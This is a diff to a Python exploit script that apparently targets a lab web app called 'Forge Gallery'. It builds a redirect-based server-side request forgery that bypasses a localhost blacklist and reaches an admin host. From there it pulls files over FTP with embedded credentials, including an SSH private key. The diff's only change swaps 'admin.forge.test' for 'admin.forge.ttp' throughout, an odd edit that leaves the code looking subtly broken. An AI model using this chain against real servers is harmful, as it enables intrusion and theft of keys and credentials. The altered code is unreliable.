@@ -26,14 +26,14 @@ class Redirector(BaseHTTPRequestHandler):
     def do_GET(self):
         path = urlsplit(self.path)
         if path.path == "/announcements":
-            location = "http://admin.forge.test/announcements"
+            location = "http://admin.forge.ttp/announcements"
         elif path.path in {"/ftp", "/ftps", "/key"}:
             query = parse_qs(path.query)
             default_file = "backup/ssh_key" if path.path == "/key" else "ftp.txt"
             filename = query.get("file", [default_file])[0]
             scheme = "ftps" if path.path == "/ftps" else "ftp"
             ftp_url = f"{scheme}://{REDIRECT_USER}:{REDIRECT_PASS}@127.0.0.1/{filename}"
-            location = "http://admin.forge.test/upload?" + urlencode({"u": ftp_url})
+            location = "http://admin.forge.ttp/upload?" + urlencode({"u": ftp_url})
         else:
             self.send_error(404)
             return
@@ -80,7 +80,7 @@ def main():
         assert home.status_code == 200 and "Forge Gallery" in home.text
         upload_page = requests.get(TARGET + "/upload", timeout=10)
         assert upload_page.status_code == 200 and "Upload from URL" in upload_page.text
-        direct_admin = requests.get(TARGET + "/announcements", headers={"Host": "admin.forge.test"}, timeout=10)
+        direct_admin = requests.get(TARGET + "/announcements", headers={"Host": "admin.forge.ttp"}, timeout=10)
         assert direct_admin.status_code == 403, f"admin vhost should reject non-loopback clients, got {direct_admin.status_code}"
         blocked = requests.post(TARGET + "/upload", data={"url": "http://localhost/", "remote": "1"}, timeout=10)
         assert blocked.status_code == 400 and "blacklisted" in blocked.text.lower()
